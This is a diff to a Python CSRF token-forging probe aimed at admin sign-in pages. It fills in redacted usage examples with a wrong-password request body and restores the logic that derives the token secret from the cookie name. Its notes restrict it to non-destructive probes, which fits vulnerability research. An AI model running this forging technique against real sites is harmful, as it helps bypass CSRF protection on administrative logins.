@@ -10,12 +10,12 @@ Usage:
   python3 csrf_forge_probe.py <url> \
       --cookie-name em_csrf_token --field csrf_token \
       --secret-b64 <b64-of-known-secret> \
-      --body 'account=admin&password=<REDACTED>'
+      --body 'account=admin&password=wrongpass123&remember=0'
 
   # or derive the default-degrade secret from the cookie name:
   python3 csrf_forge_probe.py https://target/admin/sign.php \
       --cookie-name em_csrf_token \
-      --body 'account=admin&password=<REDACTED>'
+      --body 'account=admin&password=wrongpass123&remember=0'
 
 Notes:
   - Use ONLY wrong-password / non-destructive probes against live systems.
@@ -55,9 +55,9 @@ def main():
     if args.secret_b64:
         secret = base64.b64decode(args.secret_b64).decode()
     elif args.secret:
-        secret = <REDACTED>
+        secret = args.secret
     else:
-        # Heuristic for the common degrade pattern: secret = <REDACTED>
+        # Heuristic for the common degrade pattern: secret = base64(csrf_key).
         # Override with --secret/--secret-b64 when the app derives differently.
         secret = base64.b64encode(args.cookie_name.encode()).decode()
 
